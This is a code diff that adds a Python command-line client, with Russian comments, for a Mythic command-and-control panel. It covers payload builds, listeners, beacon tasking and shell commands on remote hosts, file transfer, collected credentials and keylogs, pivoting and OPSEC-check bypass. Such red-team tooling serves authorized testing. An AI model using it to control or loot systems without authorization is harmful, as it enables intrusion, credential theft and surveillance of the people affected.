+    "--host": "host",
+    "--port": "port",
+    "--username": "username",
+    "--password": "password",
+    "--timeout": "timeout",
+}
+GLOBAL_FLAGS = {"--no-ssl": "no_ssl"}
+
+
+# ---- сервисы-потребители: журналирование, вебхуки, триггеры, вход ----------------------------
+
+SERVICE_TYPES = {
+    "log": (
+        "new_callback",
+        "new_credential",
+        "new_file",
+        "new_artifact",
+        "new_task",
+        "new_payload",
+        "new_keylog",
+        "new_response",
+    ),
+    "webhook": ("new_callback", "new_feedback", "new_startup", "new_alert", "new_custom"),
+}
+
+
+def cmd_service_list(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    return {
+        "services": panel.gql(
+            "{ consuming_container(order_by:{id:asc}) { id name type description semver"
+            " container_running deleted subscriptions } }"
+        )["consuming_container"]
+    }
+
+
+def subscribed_services(panel: Panel, kind: str, service_type: str) -> list[dict[str, Any]]:
+    """Работающие сервисы-потребители нужного вида (журнал или вебхук), подписанные на событие."""
+    wanted = "logging" if kind == "log" else "webhook"
+    found = []
+    for item in panel.gql(
+        "{ consuming_container(where:{deleted:{_eq:false}, container_running:{_eq:true}})"
+        " { name type subscriptions } }"
+    )["consuming_container"]:
+        subscriptions = item.get("subscriptions") or []
+        if isinstance(subscriptions, str):
+            subscriptions = json.loads(subscriptions)
+        if item["type"] == wanted and service_type in subscriptions:
+            found.append(item)
+    return found
+
+
+def cmd_service_test(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    """Пробное сообщение в открытую операцию: им проверяют, что сервис его получает."""
+    # без подписанного сервиса панель ждёт ответа полминуты и отказывает — проверяем заранее
+    if not subscribed_services(panel, args.kind, args.type):
+        raise ToolError(f"нет работающего сервиса-потребителя, подписанного на «{args.type}»")
+    current_operation(panel)
+    mutation = "consumingServicesTestLog" if args.kind == "log" else "consumingServicesTestWebhook"
+    return panel.checked(
+        f"mutation($t:String!){{ {mutation}(service_type:$t) {{ status error }} }}", t=args.type
+    )
+
+
+def cmd_browser_container_list(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    return {
+        "containers": panel.gql(
+            "{ custombrowser(order_by:{id:asc}) { id name type semver description container_running"
+            " deleted } }"
+        )["custombrowser"]
+    }
+
+
+def parse_env_file(text: str) -> dict[str, str]:
+    values: dict[str, str] = {}
+    for raw in text.splitlines():
+        line = raw.strip()
+        if not line or line.startswith("#"):
+            continue
+        # как у mythicctl: строка «export KEY=VALUE» читается так же, как «KEY=VALUE»
+        line = line[len("export ") :].strip() if line.startswith("export ") else line
+        key, separator, value = line.partition("=")
+        if separator and key.strip():
+            values[key.strip()] = value.strip().strip("\"'")
+    return values
+
+
+def connect(args: argparse.Namespace) -> Panel:
+    """Панель из флагов, окружения и файла учётных данных (флаг > окружение > файл)."""
+    stored: dict[str, str] = {}
+    if args.config:
+        candidates = [args.config]
+    elif os.environ.get(CREDENTIALS_ENV):
+        candidates = [os.environ[CREDENTIALS_ENV]]
+    else:
+        candidates = list(CREDENTIALS_DEFAULTS)
+    for candidate in candidates:
+        path = os.path.expanduser(candidate)
+        if os.path.isfile(path):
+            with open(path, encoding="utf-8") as source:
+                stored = parse_env_file(source.read())
+            break
+
+    def value(flag: Any, name: str) -> str:
+        return str(flag or os.environ.get(name) or stored.get(name) or "")
+
+    host, port = value(args.host, "MYTHIC_HOST"), value(args.port, "MYTHIC_PORT")
+    username, password = value(args.username, "MYTHIC_USERNAME"), value(args.password, "MYTHIC_PASSWORD")
+    missing = [
+        name
+        for name, present in (
+            ("MYTHIC_HOST", host),
+            ("MYTHIC_PORT", port),
+            ("MYTHIC_USERNAME", username),
+            ("MYTHIC_PASSWORD", password),
+        )
+        if not present
+    ]
+    if missing:
+        raise ToolError(
+            "не заданы параметры подключения к панели: "
+            + ", ".join(missing)
+            + ". Экземпляр Mythic выдаёт проекту платформа; проверьте файл /etc/mythicctl/credentials"
+        )
+    args.callback_host = stored.get("MYTHIC_CALLBACK_HOST") or ""
+    args.listener_ports = stored.get("MYTHIC_LISTENER_PORTS") or ""
+    return Panel(f"{'http' if args.no_ssl else 'https'}://{host}:{port}", username, password)
+
+
+def build_parser() -> argparse.ArgumentParser:
+    parser = argparse.ArgumentParser(
+        prog="mythic-cli",
+        description="Работа с экземпляром Mythic проекта через панель.",
+        formatter_class=argparse.RawDescriptionHelpFormatter,
+        epilog=__doc__,
+    )
+    parser.add_argument("--config", help="файл учётных данных (по умолчанию /etc/mythicctl/credentials)")
+    parser.add_argument("--host", help="адрес панели")
+    parser.add_argument("--port", type=int, help="порт панели")
+    parser.add_argument("--username", help="имя пользователя панели")
+    parser.add_argument("--password", help="пароль пользователя панели")
+    parser.add_argument("--no-ssl", action="store_true", help="панель отвечает по http")
+    parser.add_argument(
+        "--timeout", type=float, default=120, help="сколько секунд ждать сборку или задачу (по умолчанию 120)"
+    )
+    group = parser.add_subparsers(dest="group", required=True)
+
+    def leaf(parent: Any, name: str, about: str, handler: Handler) -> argparse.ArgumentParser:
+        tool = parent.add_parser(name, help=about)
+        tool.set_defaults(handler=handler, action=name)
+        return tool
+
+    def branch(name: str, about: str) -> Any:
+        return group.add_parser(name, help=about).add_subparsers(dest="action", required=True)
+
+    def wait_options(tool: argparse.ArgumentParser) -> None:
+        tool.add_argument("--no-wait", action="store_true", help="не ждать результата, вернуть номер задачи")
+
+    # экземпляр и каталог
+    status = group.add_parser("status", help="экземпляр: панель, учётная запись, операция, слушатели")
+    status.set_defaults(handler=cmd_status, group="status", action="info")
+    profile = branch("profile", "C2-профили")
+    leaf(profile, "list", "профили и состояние их серверов", cmd_profile_list)
+    tool = leaf(profile, "params", "параметры профиля", cmd_profile_params)
+    tool.add_argument("name", help="имя профиля, например http")
+    types = branch("agent-type", "типы нагрузок")
+    leaf(types, "list", "типы нагрузок", cmd_agent_type_list)
+    tool = leaf(types, "info", "ОС, параметры сборки, профили типа нагрузки", cmd_agent_type_info)
+    tool.add_argument("name", help="тип нагрузки, например poseidon")
+    commands = branch("command", "команды маяков")
+    tool = leaf(commands, "list", "команды типа нагрузки", cmd_command_list)
+    tool.add_argument("type", help="тип нагрузки")
+    tool = leaf(commands, "params", "параметры команды", cmd_command_params)
+    tool.add_argument("type", help="тип нагрузки")
+    tool.add_argument("command", help="имя команды, например shell")
+
+    # слушатели
+    listener = branch("listener", "слушатели проекта")
+    tool = leaf(listener, "list", "пул слушателей", cmd_listener_list)
+    tool.add_argument("--no-check", action="store_true", help="не проверять, открыт ли порт")
+    tool = leaf(listener, "start", "поднять сервер профиля", cmd_listener_start)
+    tool.add_argument("name", help="имя профиля")
+    tool = leaf(listener, "stop", "остановить сервер профиля", cmd_listener_stop)
+    tool.add_argument("name", help="имя профиля")
+
+    # нагрузки
+    payload = branch("payload", "нагрузки")
+    tool = leaf(payload, "build", "собрать нагрузку", cmd_payload_build)
+    tool.add_argument("--type", required=True, help="тип нагрузки, например poseidon или apollo")
+    tool.add_argument("--os", help="ОС: linux, windows, macos (по умолчанию первая возможная)")
+    tool.add_argument("--arch", help="архитектура (параметр сборки architecture)")
+    tool.add_argument("--format", help="формат вывода (параметр сборки output_type)")
+    tool.add_argument("--listener", type=int, help="порт слушателя из пула (по умолчанию первый http)")
+    tool.add_argument(
+        "--command",
+        action="append",
+        help="команда, которую включить в нагрузку; можно несколько раз (у типа нагрузки с подгрузкой команд)",
+    )
+    tool.add_argument(
+        "--command-group",
+        action="append",
+        help="группа команд нагрузки, которую включить; можно несколько раз",
+    )
+    tool.add_argument("--build", action="append", help="параметр сборки K=V, можно несколько раз")
+    tool.add_argument("--c2", action="append", help="параметр профиля K=V, можно несколько раз")
+    tool.add_argument("--description", help="описание нагрузки")
+    tool.add_argument("--filename", help="имя файла нагрузки")
+    tool.add_argument("--output", help="скачать готовый файл: путь или каталог")
+    wait_options(tool)
+    tool = leaf(payload, "list", "нагрузки экземпляра", cmd_payload_list)
+    tool.add_argument("--type", help="только этот тип нагрузки")
+    tool.add_argument("--limit", type=int, default=50)
+    tool = leaf(payload, "show", "нагрузка с параметрами сборки и профиля", cmd_payload_show)
+    tool.add_argument("uuid", help="идентификатор нагрузки")
+    tool = leaf(payload, "download", "скачать файл нагрузки", cmd_payload_download)
+    tool.add_argument("uuid", help="идентификатор нагрузки")
+    tool.add_argument("--output", default=".", help="куда сохранить (по умолчанию текущий каталог)")
+    tool = leaf(payload, "rebuild", "пересобрать нагрузку", cmd_payload_rebuild)
+    tool.add_argument("uuid", help="идентификатор нагрузки")
+    tool = leaf(payload, "remove", "пометить нагрузку удалённой", cmd_payload_remove)
+    tool.add_argument("uuid", help="идентификатор нагрузки")
+
+    # маяки
+    callback = branch("callback", "маяки")
+    tool = leaf(callback, "list", "маяки проекта", cmd_callback_list)
+    tool.add_argument("--all", action="store_true", help="вместе с неактивными")
+    tool.add_argument("--limit", type=int, default=100)
+    tool = leaf(callback, "show", "маяк, его связи и последние задачи", cmd_callback_show)
+    tool.add_argument("id", type=int, help="номер маяка")
+    tool.add_argument("--limit", type=int, default=20, help="сколько последних задач показать")
+    leaf(callback, "graph", "связи между маяками", cmd_callback_graph)
+    tool = leaf(callback, "link", "связать два маяка (пивот)", cmd_callback_link)
+    tool.add_argument("source", type=int, help="маяк, через который идёт связь")
+    tool.add_argument("destination", type=int, help="маяк на дальнем узле")
+    tool.add_argument("--profile", help="C2-профиль связи (по умолчанию http)")
+    tool = leaf(callback, "unlink", "убрать связь", cmd_callback_unlink)
+    tool.add_argument("id", type=int, help="номер связи")
+    tool = leaf(callback, "remove", "прекратить слежение за маяком", cmd_callback_remove)
+    tool.add_argument("id", type=int, help="номер маяка")
+    tool.add_argument("--delete", action="store_true", help="удалить маяк с его задачами")
+    tool = leaf(callback, "edit", "изменить сведения о маяке", cmd_callback_edit)
+    tool.add_argument("id", type=int, help="номер маяка")
+    tool.add_argument("--description")
+    tool.add_argument("--host", dest="host_name")
+    tool.add_argument("--user")
+    tool.add_argument("--sleep", help="интервал и дрожание, например 10s/5s")
+    tool.add_argument("--os")
+    tool.add_argument("--arch")
+    lock = tool.add_mutually_exclusive_group()
+    lock.add_argument("--lock", action="store_true", help="запретить задачи маяку")
+    lock.add_argument("--unlock", action="store_true", help="снять запрет")
+    tool = leaf(callback, "create", "зарегистрировать маяк вручную", cmd_callback_create)
+    tool.add_argument("--payload", required=True, help="идентификатор нагрузки, к которой относится маяк")
+    tool.add_argument("--host", dest="host_name", help="имя узла")
+    tool.add_argument("--user")
+    tool.add_argument("--domain")
+    tool.add_argument("--ip", help="адрес узла: панель ищет по нему имя узла, незнакомый адрес даёт UNKNOWN")
+    tool.add_argument("--external-ip")
+    tool.add_argument("--process", help="имя процесса")
+    tool.add_argument("--sleep", help="интервал и дрожание, например 10s/5s")
+    tool.add_argument("--description")
+    tool.add_argument("--extra", help="прочие поля маяка объектом JSON")
+
+    # задачи
+    task = branch("task", "задачи маякам")
+    tool = leaf(task, "create", "выдать команду маяку", cmd_task_create)
+    tool.add_argument("callback", type=int, help="номер маяка")
+    tool.add_argument("command", help="команда, например shell, ls, upload")
+    tool.add_argument("text", nargs="*", help="текст команды, если у неё нет именованных параметров")
+    tool.add_argument("--arg", action="append", help="именованный параметр K=V, можно несколько раз")
+    tool.add_argument("--json", help="параметры объектом JSON, дополняет --arg")
+    tool.add_argument("--file", action="append", help="файл с диска для команды, можно несколько раз")
+    tool.add_argument("--comment", help="комментарий к задаче")
+    wait_options(tool)
+    tool = leaf(task, "list", "задачи", cmd_task_list)
+    tool.add_argument("--callback", type=int, help="только задачи этого маяка")
+    tool.add_argument("--status", help="только задачи в этом состоянии")
+    tool.add_argument("--limit", type=int, default=50)
+    tool = leaf(task, "output", "состояние и вывод задачи", cmd_task_output)
+    tool.add_argument("id", type=int, help="номер задачи")
+    tool.add_argument("--no-wait", action="store_true", help="не дожидаться завершения")
+    tool = leaf(task, "comment", "изменить комментарий задачи", cmd_task_comment)
+    tool.add_argument("id", type=int, help="номер задачи")
+    tool.add_argument("comment", help="новый комментарий")
+    tool = leaf(task, "artifact", "артефакты задачи", cmd_task_artifact)
+    tool.add_argument("id", type=int, help="номер задачи")
+    tool = leaf(
+        task,
+        "reissue",
+        "выдать задачу повторно; панель 3.4 это не умеет и ответит Function not implemented",
+        cmd_task_reissue,
+    )
+    tool.add_argument("id", type=int, help="номер задачи")
+    tool = leaf(
+        task, "opsec-bypass", "разрешить задачу, заблокированную проверкой OPSEC", cmd_task_opsec_bypass
+    )
+    tool.add_argument("id", type=int, help="номер задачи")
+
+    # частые действия — одной строкой
+    shell = group.add_parser("shell", help="команда оболочки на узле маяка")
+    shell.add_argument("callback", type=int, help="номер маяка")
+    shell.add_argument("command", help="команда оболочки")
+    wait_options(shell)
+    shell.set_defaults(handler=cmd_shell, group="shell", action="run")
+    upload = group.add_parser("upload", help="файл с диска — на узел маяка")
+    upload.add_argument("callback", type=int, help="номер маяка")
+    upload.add_argument("local", help="файл на диске")
+    upload.add_argument("remote", help="путь на узле")
+    upload.add_argument("--arg", action="append", help="дополнить параметры команды upload")
+    wait_options(upload)
+    upload.set_defaults(handler=cmd_upload, group="upload", action="put")
+    download = group.add_parser("download", help="файл с узла маяка — на диск")
+    download.add_argument("callback", type=int, help="номер маяка")
+    download.add_argument("remote", help="путь на узле")
+    download.add_argument("--output", help="куда сохранить (по умолчанию не сохранять)")
+    download.add_argument("--no-wait", action="store_true", help="не дожидаться завершения")
+    download.set_defaults(handler=cmd_download, group="download", action="get")
+
+    # собранное
+    file = branch("file", "файлы")
+    tool = leaf(file, "list", "файлы и скриншоты, собранные с узлов", cmd_file_list)
+    tool.add_argument("--callback", type=int, help="только этого маяка")
+    tool.add_argument("--command", help="только этой команды, например download или screenshot")
+    tool.add_argument("--limit", type=int, default=100)
+    tool = leaf(file, "download", "скачать файл из панели", cmd_file_download)
+    tool.add_argument("id", type=int, help="номер файла из file list")
+    tool.add_argument("--output", default=".", help="куда сохранить")
+    tool = leaf(file, "preview", "прочитать файл из панели без записи на диск", cmd_file_preview)
+    tool.add_argument("ref", help="номер файла из file list или agent_file_id")
+    tool = leaf(file, "update", "комментарий или имя файла, пометить удалённым", cmd_file_update)
+    tool.add_argument("id", type=int, help="номер файла из file list")
+    tool.add_argument("--comment")
+    tool.add_argument("--rename", help="новое имя файла")
+    tool.add_argument("--delete", action="store_true")
+    tool = leaf(file, "upload", "файл с диска — в хранилище панели", cmd_file_upload)
+    tool.add_argument("path", help="файл на диске")
+    tool.add_argument("--delete-after-fetch", action="store_true", help="удалить после первого получения")
+    artifact = branch("artifact", "артефакты на узлах")
+    tool = leaf(artifact, "list", "артефакты, оставленные задачами", cmd_artifact_list)
+    tool.add_argument("--callback", type=int, help="только этого маяка")
+    tool.add_argument("--limit", type=int, default=100)
+    tool = leaf(artifact, "add", "добавить артефакт", cmd_artifact_add)
+    tool.add_argument("--artifact", required=True, help="что оставлено")
+    tool.add_argument("--base", help="основной артефакт")
+    tool.add_argument("--host", dest="host_name", help="узел")
+    tool.add_argument("--task", type=int, help="номер задачи")
+    tool.add_argument("--needs-cleanup", action="store_true", help="требует уборки")
+    tool = leaf(artifact, "resolve", "пометить артефакт убранным", cmd_artifact_resolve)
+    tool.add_argument("id", type=int, help="номер артефакта")
+    credential = branch("credential", "учётные данные")
+    tool = leaf(credential, "list", "учётные данные, собранные маяками", cmd_credential_list)
+    tool.add_argument("--type", help="только этого типа")
+    tool.add_argument("--limit", type=int, default=200)
+    tool = leaf(credential, "add", "добавить учётные данные", cmd_credential_add)
+    tool.add_argument("--account", required=True, help="учётная запись")
+    tool.add_argument("--credential", required=True, help="пароль, хеш или токен")
+    tool.add_argument("--type", help="тип, например password, hash, ticket, key")
+    tool.add_argument("--realm", help="домен или область")
+    tool.add_argument("--comment")
+    tool = leaf(credential, "update", "изменить учётные данные", cmd_credential_update)
+    tool.add_argument("id", type=int, help="номер из credential list")
+    tool.add_argument("--account")
+    tool.add_argument("--secret", help="пароль, хеш или токен")
+    tool.add_argument("--type", help="тип, например password, hash, ticket, key")
+    tool.add_argument("--realm")
+    tool.add_argument("--comment")
+    tool.add_argument("--metadata", help="объект JSON с метаданными")
+    tool = leaf(credential, "remove", "пометить учётные данные удалёнными", cmd_credential_remove)
+    tool.add_argument("id", type=int, help="номер из credential list")
+    tool = leaf(branch("keylog", "кейлоги"), "list", "нажатия клавиш, собранные маяками", cmd_keylog_list)
+    tool.add_argument("--callback", type=int, help="только этого маяка")
+    tool.add_argument("--limit", type=int, default=200)
+
+    # доставка через слушатель
+    host = branch("host", "файлы на слушателе (отдаёт не каждый профиль)")
+    tool = leaf(host, "add", "разместить файл на слушателе", cmd_host_add)
+    tool.add_argument("--profile", required=True, help="C2-профиль, например http")
+    tool.add_argument("--file", required=True, help="файл на диске или agent_file_id уже выгруженного")
+    tool.add_argument(
+        "--url", required=True, help="путь, по которому файл будет доступен, например updates/x"
+    )
+    tool.add_argument("--alert", action="store_true", help="сообщать при скачивании")
+    tool = leaf(host, "remove", "убрать файл со слушателя", cmd_host_remove)
+    tool.add_argument("--profile", required=True, help="C2-профиль")
+    tool.add_argument("--file", required=True, help="agent_file_id")
+    tool.add_argument("--url", required=True, help="путь, по которому файл размещён")
+    # ---- второй этап: управление
+    # операция и операторы
+    operation = branch("operation", "операция")
+    leaf(operation, "show", "операция и её участники", cmd_operation_show)
+    leaf(operation, "list", "операции панели и какая из них открыта", cmd_operation_list)
+    tool = leaf(operation, "create", "создать операцию", cmd_operation_create)
+    tool.add_argument("--name", required=True, help="имя новой операции")
+    tool = leaf(
+        operation,
+        "use",
+        "открыть операцию: списки маяков, задач и собранного показывают её",
+        cmd_operation_use,
+    )
+    tool.add_argument("id", type=int, help="номер операции из operation list")
+    tool = leaf(operation, "webhook-test", "отправить сообщение вебхуку операции", cmd_operation_webhook_test)
+    tool.add_argument("--type", help="new_callback, new_feedback или new_custom (по умолчанию new_custom)")
+    tool.add_argument("--data", help="объект JSON с сообщением; значения — только строки")
+    tool = leaf(operation, "update", "переименовать, баннер, канал, вебхук, завершить", cmd_operation_update)
+    tool.add_argument("id", type=int, nargs="?", help="номер операции (по умолчанию открытая)")
+    tool.add_argument("--name", help="новое имя операции")
+    tool.add_argument("--admin", type=int, help="идентификатор оператора-администратора")
+    tool.add_argument("--banner-color", help="цвет баннера")
+    tool.add_argument("--banner-text", help="текст баннера")
+    tool.add_argument("--channel", help="канал уведомлений")
+    tool.add_argument("--webhook", help="адрес вебхука")
+    tool.add_argument("--complete", action="store_true", help="пометить операцию завершённой")
+    tool.add_argument("--delete", action="store_true", help="пометить операцию удалённой")
+    tool = leaf(operation, "log-list", "журнал событий операции", cmd_operation_log_list)
+    tool.add_argument("--warnings", action="store_true", help="только предупреждения")
+    tool.add_argument("--unresolved", action="store_true", help="только неразобранные")
+    tool.add_argument("--limit", type=int, default=100)
+    tool = leaf(operation, "log-add", "записать событие в журнал операции", cmd_operation_log_add)
+    tool.add_argument("--message", required=True, help="текст события")
+    tool.add_argument("--level", help="уровень: info, warning, error")
+    tool.add_argument("--source", help="источник события")
+    tool.add_argument("--warning", action="store_true", help="событие — предупреждение")
+    tool = leaf(operation, "log-resolve", "пометить событие разобранным", cmd_operation_log_resolve)
+    tool.add_argument("id", type=int, help="номер события")
+
+    operator = branch("operator", "операторы")
+    leaf(operator, "list", "операторы панели", cmd_operator_list)
+    tool = leaf(operator, "add", "создать оператора", cmd_operator_add)
+    tool.add_argument("--username", required=True, dest="name")
+    tool.add_argument("--password", required=True, dest="secret")
+    tool.add_argument("--email")
+    tool.add_argument("--bot", action="store_true", help="учётная запись автоматики")
+    tool = leaf(operator, "status", "включить, назначить админом, удалить оператора", cmd_operator_status)
+    tool.add_argument("id", type=int, help="идентификатор оператора")
+    tool.add_argument("--activate", action="store_true")
+    tool.add_argument("--inactive", action="store_true")
+    tool.add_argument("--promote", action="store_true", help="назначить администратором")
+    tool.add_argument("--demote", action="store_true", help="снять администрирование")
+    tool.add_argument("--delete", action="store_true")
+    tool = leaf(operator, "password", "сменить пароль оператора", cmd_operator_password)
+    tool.add_argument("id", type=int, help="идентификатор оператора")
+    tool.add_argument("--new", required=True, help="новый пароль")
+    tool.add_argument("--old", help="старый пароль (для смены собственного)")
+    tool.add_argument("--email", help="заодно задать почту")
+    tool = leaf(
+        operator, "preferences", "предпочтения оператора: показать или задать", cmd_operator_preferences
+    )
+    tool.add_argument("--set", help="объект JSON с предпочтениями")
+    tool = leaf(operator, "secrets", "секреты оператора: показать или задать", cmd_operator_secrets)
+    tool.add_argument("id", type=int, help="идентификатор оператора")
+    tool.add_argument("--set", help="объект JSON с секретами")
+    leaf(operator, "member-list", "участники операции", cmd_operator_member_list)
+    tool = leaf(operator, "member-add", "добавить оператора в операцию", cmd_operator_member_add)
+    tool.add_argument("id", type=int, help="идентификатор оператора")
+    tool.add_argument("--view", choices=["operators", "spectators"], help="режим просмотра")
+    tool = leaf(operator, "member-remove", "убрать оператора из операции", cmd_operator_member_remove)
+    tool.add_argument("id", type=int, help="идентификатор оператора")
+
+    # метки
+    tagtype = branch("tagtype", "типы меток")
+    leaf(tagtype, "list", "типы меток", cmd_tagtype_list)
+    tool = leaf(tagtype, "add", "создать тип метки", cmd_tagtype_add)
+    tool.add_argument("--name", required=True)
+    tool.add_argument("--color", help="цвет: blue, green, red, yellow, purple, orange")
+    tool.add_argument("--description")
+    tool = leaf(tagtype, "remove", "удалить тип метки", cmd_tagtype_remove)
+    tool.add_argument("id", type=int)
+    tool = leaf(tagtype, "import", "импортировать типы меток из выгрузки", cmd_tagtype_import)
+    tool.add_argument("--file", help="файл JSON с массивом типов меток")
+    tool.add_argument("--json", help="массив JSON с типами меток")
+    tag = branch("tag", "метки")
+    tool = leaf(tag, "list", "метки и где они стоят", cmd_tag_list)
+    tool.add_argument("--type", help="имя типа метки")
+    tool.add_argument("--callback", type=int)
+    tool.add_argument("--task", type=int)
+    tool.add_argument("--payload", help="идентификатор нагрузки")
+    tool.add_argument("--limit", type=int, default=200)
+    tool = leaf(tag, "add", "поставить метку", cmd_tag_add)
+    tool.add_argument("--type", required=True, help="имя или идентификатор типа метки")
+    tool.add_argument("--callback", type=int, help="номер маяка")
+    tool.add_argument("--task", type=int, help="номер задачи")
+    tool.add_argument("--payload", type=int, help="идентификатор нагрузки (число)")
+    tool.add_argument("--credential", type=int)
+    tool.add_argument("--file", type=int, help="номер файла из file list")
+    tool.add_argument("--keylog", type=int, help="номер записи кейлога")
+    tool.add_argument("--tree", type=int, help="номер записи файлового дерева из file tree")
+    tool.add_argument("--response", type=int, help="номер вывода задачи")
+    tool.add_argument("--artifact", type=int, help="номер артефакта")
+    tool.add_argument("--url", help="метка-ссылка")
+    tool.add_argument("--source", help="источник метки")
+    tool.add_argument("--data", action="append", help="данные метки K=V, можно несколько раз")
+    tool = leaf(tag, "remove", "снять метку", cmd_tag_remove)
+    tool.add_argument("id", type=int)
+
+    # отчёты
+    report = branch("report", "отчёты")
+    tool = leaf(report, "generate", "сформировать отчёт операции", cmd_report_generate)
+    tool.add_argument("--format", default="html", help="html, json, markdown, pdf, plain")
+    tool.add_argument("--output", default=".", help="куда сохранить")
+    tool.add_argument("--mitre-overall", action="store_true", help="общая сводка по MITRE")
+    tool.add_argument("--mitre-per-task", action="store_true", help="MITRE по каждой задаче")
+    tool.add_argument("--no-output", action="store_true", help="без вывода задач")
+    tool.add_argument("--exclude-host", action="append", help="исключить узел")
+    tool.add_argument("--exclude-user", action="append", help="исключить пользователя")
+    tool.add_argument("--exclude-id", action="append", help="исключить маяк")
+    leaf(report, "list", "отчёты операции", cmd_report_list)
+    tool = leaf(report, "download", "скачать отчёт", cmd_report_download)
+    tool.add_argument("id", type=int, help="номер файла из report list")
+    tool.add_argument("--output", default=".", help="куда сохранить")
+
+    # MITRE ATT&CK
+    attack = branch("attack", "MITRE ATT&CK")
+    tool = leaf(attack, "list", "техники MITRE", cmd_attack_list)
+    tool.add_argument("--search", help="поиск по имени или номеру")
+    tool.add_argument("--tactic", help="тактика")
+    tool.add_argument("--limit", type=int, default=1000)
+    tool = leaf(attack, "add", "привязать технику к задаче", cmd_attack_add)
+    tool.add_argument("task", type=int, help="номер задачи")
+    tool.add_argument("technique", help="номер техники, например T1059.004")
+    tool = leaf(attack, "remove", "отвязать технику от задачи", cmd_attack_remove)
+    tool.add_argument("id", type=int, help="номер привязки из attack task")
+    tool = leaf(attack, "task", "техники задачи", cmd_attack_task)
+    tool.add_argument("task", type=int, help="номер задачи")
+
+    # токены и порты соединений
+    token = branch("token", "токены")
+    leaf(token, "api-list", "токены API", cmd_token_api_list)
+    tool = leaf(token, "api-create", "создать токен API", cmd_token_api_create)
+    tool.add_argument("--name", required=True)
+    tool.add_argument("--type", help="User, Sync или Tracking (по умолчанию User)")
+    tool = leaf(token, "api-remove", "отозвать токен API", cmd_token_api_remove)
+    tool.add_argument("id", type=int)
+    tool = leaf(token, "list", "маркеры доступа узлов (logon-токены маяков)", cmd_callback_token_list)
+    tool.add_argument("--callback", type=int)
+    tool.add_argument("--limit", type=int, default=200)
+    tool = leaf(token, "remove", "удалить маркер доступа", cmd_callback_token_remove)
+    tool.add_argument("id", type=int)
+    tool = leaf(callback, "port-list", "порты соединений маяка (SOCKS и другие)", cmd_callback_port_list)
+    tool.add_argument("--callback", type=int)
+    tool.add_argument("--all", action="store_true", help="вместе с удалёнными")
+    tool.add_argument("--limit", type=int, default=200)
+    for name, about, handler in (
+        ("port-start", "включить порт соединения", cmd_callback_port_start),
+        ("port-stop", "выключить порт соединения", cmd_callback_port_stop),
+        ("port-check", "проверить порт соединения", cmd_callback_port_check),
+    ):
+        tool = leaf(callback, name, about, handler)
+        tool.add_argument("id", type=int, help="номер порта из callback port-list")
+
+    # настройки и триггеры
+    setting = branch("setting", "настройки панели")
+    leaf(setting, "show", "глобальные настройки", cmd_setting_show)
+    tool = leaf(setting, "set", "изменить настройки (правка вливается в текущие)", cmd_setting_set)
+    tool.add_argument("--json", required=True, help="объект JSON с новыми значениями")
+
+    eventing = branch("eventing", "триггеры")
+    tool = leaf(eventing, "list", "триггеры и их последний запуск", cmd_eventing_list)
+    tool.add_argument("--active", action="store_true", help="только включённые")
+    tool.add_argument("--limit", type=int, default=200)
+    tool = leaf(eventing, "show", "триггер с шагами", cmd_eventing_show)
+    tool.add_argument("id", type=int, help="идентификатор триггера")
+    tool = leaf(eventing, "run", "запустить триггер вручную", cmd_eventing_run)
+    tool.add_argument("id", type=int, help="идентификатор триггера")
+    tool.add_argument("--env", help="объект JSON с переменными запуска")
+    tool.add_argument(
+        "--context",
+        help="запустить по каждому объекту: callback_id, payload_id, task_id, filemeta_id или response_id",
+    )
+    tool.add_argument("--ids", type=int, nargs="+", help="номера объектов для --context")
+    tool = leaf(eventing, "export", "выгрузить описание триггера для переноса", cmd_eventing_export)
+    tool.add_argument("id", type=int, help="идентификатор триггера")
+    tool.add_argument("--format", default="json", help="json или yaml")
+    tool.add_argument("--no-steps", action="store_true", help="только определение триггера, без шагов")
+    tool = leaf(eventing, "verify", "проверить файл с описанием триггера до импорта", cmd_eventing_verify)
+    tool.add_argument("file", help="файл с описанием триггера")
+    tool.add_argument("--format", default="json", help="json или yaml")
+    tool = leaf(eventing, "import", "импортировать описание триггера из файла", cmd_eventing_import)
+    tool.add_argument("--container", required=True, help="имя контейнера триггеров")
+    tool.add_argument("--file", required=True, help="файл с описанием (json или yaml)")
+    tool.add_argument("--replace", action="store_true", help="заменить прежнюю версию триггера")
+    tool = leaf(eventing, "instance-list", "запуски триггеров с шагами", cmd_eventing_instance_list)
+    tool.add_argument("--group", type=int, help="только этого триггера")
+    tool.add_argument("--limit", type=int, default=20)
+    for name, about, handler in (
+        ("instance-cancel", "отменить запуск триггера", cmd_eventing_instance_cancel),
+        ("instance-retry", "повторить запуск триггера", cmd_eventing_instance_retry),
+        ("instance-run-again", "запустить триггер заново", cmd_eventing_instance_run_again),
+    ):
+        tool = leaf(eventing, name, about, handler)
+        tool.add_argument("id", type=int, help="номер запуска из instance-list")
+    tool = leaf(eventing, "step-retry", "повторить запуск с шага", cmd_eventing_step_retry)
+    tool.add_argument("id", type=int, help="номер шага из instance-list")
+    tool.add_argument("--all-groups", action="store_true", help="повторить все группы шагов")
+    tool = leaf(eventing, "update", "включить, выключить или удалить триггер", cmd_eventing_update)
+    tool.add_argument("id", type=int, help="идентификатор триггера")
+    tool.add_argument("--activate", action="store_true")
+    tool.add_argument("--inactive", action="store_true")
+    tool.add_argument("--delete", action="store_true")
+    tool.add_argument("--config", dest="definition", help="новое описание триггера JSON")
+    leaf(eventing, "approval-list", "запуски, ждущие согласования", cmd_eventing_approval_list)
+    tool = leaf(eventing, "approval-decide", "согласовать или отклонить запуск", cmd_eventing_approval_decide)
+    tool.add_argument("id", type=int, help="номер записи из approval-list")
+    tool.add_argument("--deny", action="store_true")
+    tool = leaf(eventing, "keyword", "запустить триггеры по ключевому слову", cmd_eventing_keyword)
+    tool.add_argument("keyword", help="ключевое слово")
+    tool.add_argument("--env", help="объект JSON с переменными запуска")
+
+    tool = leaf(
+        branch("blocklist", "блоклист нагрузок"),
+        "remove",
+        "убрать запись блоклиста по имени (списка панель не отдаёт)",
+        cmd_blocklist_remove,
+    )
+    tool.add_argument("--name", required=True, help="имя записи")
+    tool.add_argument("--entry", type=int, action="append", help="номер элемента записи, можно несколько")
+
+    # команды маяка: загрузка и запреты
+    tool = leaf(commands, "loaded", "команды, подгруженные маякам", cmd_command_loaded)
+    tool.add_argument("--callback", type=int)
+    tool.add_argument("--limit", type=int, default=200)
+    tool = leaf(commands, "load", "подгрузить маяку команду", cmd_command_load)
+    tool.add_argument("callback", type=int, help="номер маяка")
+    tool.add_argument("command", nargs="+", help="команда, можно несколько")
